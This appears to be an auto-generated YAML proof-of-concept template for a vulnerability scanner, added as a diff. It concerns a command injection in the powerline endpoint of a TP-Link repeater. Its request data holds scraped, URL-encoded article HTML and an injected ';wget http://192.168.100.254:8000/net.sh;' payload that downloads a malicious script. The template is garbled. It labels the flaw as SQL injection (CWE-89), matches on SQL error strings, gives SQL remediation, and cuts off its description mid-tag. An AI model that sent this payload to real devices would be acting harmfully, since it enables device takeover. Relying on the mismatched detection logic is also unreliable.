@@ -1,0 +1,126 @@
+Id:
+VulnIde: 'vuln-Tss-19357'
+Name: 'TPLink 中继器设备命令注入漏洞分析及复现'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/admin/powerline?form=plc_device'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      %3C/pre%3E
+      %3Cp%3E成功实现对恶意文件net.sh的下载：%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745835896449494.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E其次是plc_add对应的漏洞，发送数据包如下：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /admin/powerline HTTP/1.1
+      Host: 192.168.100.2
+      User-Agent: Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:92.0) Gecko/20100101 Firefox/92.0
+      Accept: application/json, text/javascript, */*; q=0.01
+      Accept-Language: en-US,en;q=0.5
+      Accept-Encoding: gzip, deflate
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      X-Requested-With: XMLHttpRequest
+      Content-Length: 68
+      Origin: http://192.168.100.2
+      Connection: close
+      Referer: http://192.168.100.2/
+      Cookie: Authorization=Basic%20admin%3A21232f297a57a5a743894a0e4a801fc3
+      xxxxxxxxxxxxxxxxxxxxxxxxxx;wget http://192.168.100.254:8000/net.sh;
+      #不过实际抓包时，发现form参数是跟在POST的URL后面传的，不过两种传参都可以
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】TPLink 中继器设备命令注入漏洞分析及复现
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ETPLink 中继器设备命令注入漏洞分析及复现%3C/h1%3E
+  %3Cp%3E原创 Sezangel ChaMd5安全团队 2023-03-06 11:15%3C/p%3E
+  %3Cp%3E写在前面：%3Cbr%3E
+  在分析TPlink中继器设备时（这里以TL-WPA8630为代表），发现了两处可以利用的命令注入和栈溢出漏洞，因此借这个机会，将TPlink此类设备的模拟方法也进行了研究，并在本地对漏洞进行了复现。相关漏洞已经提交至CVE官网。%3C/p%3E
+  %3Cp%3E漏洞介绍：在httpd文件处理admin/powerline的sub_40A918函数中，存在两处命令注入漏洞（也可以构造栈溢出）。对plc_device对应的key参数、plc_add对应的devicePwd参数不加过滤，直接vsprintf拼接执行，造成命令注入，也可以实现栈溢出攻击。版本：TL-WPA8630 KIT(US)_V2_171011版，以及其他WPA、WR、WA等电力猫与中继器设备对应版本。%3C/p%3E
+  %3Cp%3E%3Cstrong%3E漏洞静态分析%3C/strong%3Ehttpd文件调用sub_40A918处理/admin/powerline的对应请求：%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745835890588441.png" alt="image"%3E%3C/p%3E
+  %3Cp%3Esub_40A918首先判断form参数，如果form参数是plc_device，则交给sub_40A774函数处理，如果form参数是plc_add，则交给sub_40A80C函数处理，这两个函数都有漏洞，我们依次分析。%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745835890452171.png" alt="image"%3E%3C/p%3E
+  %3Cp%3Esub_40A774函数如下，获取operation参数，如果参数是remove，则获取后续key参数，然后将key交给sub_4036A0函数处理，后续会将key的参数直接用vsprintf凭借，然后执行，既可以实现命令注入，又可以实现栈溢出。%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745835891863710.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745835891162112.png" alt="imag
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-50093）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=150093
+  https://github.com/gelusus/wxvl
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745835890588441.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745835890452171.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745835891863710.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: TPLink 中继器设备命令注入漏洞分析及复现
+    Description: |
+      【语料描述】TPLink 中继器设备命令注入漏洞分析及复现
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ETPLink 中继器设备命令注入漏洞分析及复现%3C/h1%3E
+      %3Cp%3E原创 Sezangel ChaMd5安全团队 2023-03-06 11:15%3C/p%3E
+      %3Cp%3E写在前面：%3Cbr%3E
+      在分析TPlink中继器设备时（这里以TL-WPA8630为代表），发现了两处可以利用的命令注入和栈溢出漏洞，因此借这个机会，将TPlink此类设备的模拟方法也进行了研究，并在本地对漏洞进行了复现。相关漏洞已经提交至CVE官网。%3C/p%3E
+      %3Cp%3E漏洞介绍：在httpd文件处理admin/powerline的sub_40A918函数中，存在两处命令注入漏洞（也可以构造栈溢出）。对plc_device对应的key参数、plc_add对应的devicePwd参数不加过滤，直接vsprintf拼接执行，造成命令注入，也可以实现栈溢出攻击。版本：TL-WPA8630 KIT(US)_V2_171011版，以及其他WPA、WR、WA等电力猫与中继器设备对应版本。%3C/p%3E
+      %3Cp%3E%3Cstrong%3E漏洞静态分析%3C/strong%3Ehttpd文件调用sub_40A918处理/admin/powerline的对应请求：%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745835890588441.png" alt="image"%3E%3C/p%3E
+      %3Cp%3Esub_40A918首先判断form参数，如果form参数是plc_device，则交给sub_40A774函数处理，如果form参数是plc_add，则交给sub_40A80C函数处理，这两个函数都有漏洞，我们依次分析。%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745835890452171.png" alt="image"%3E%3C/p%3E
+      %3Cp%3Esub_40A774函数如下，获取operation参数，如果参数是remove，则获取后续key参数，然后将key交给sub_4036A0函数处理，后续会将key的参数直接用vsprintf凭借，然后执行，既可以实现命令注入，又可以实现栈溢出。%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745835891863710.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745835891162112.png" alt="imag
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-50093）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-50093)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-50093). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
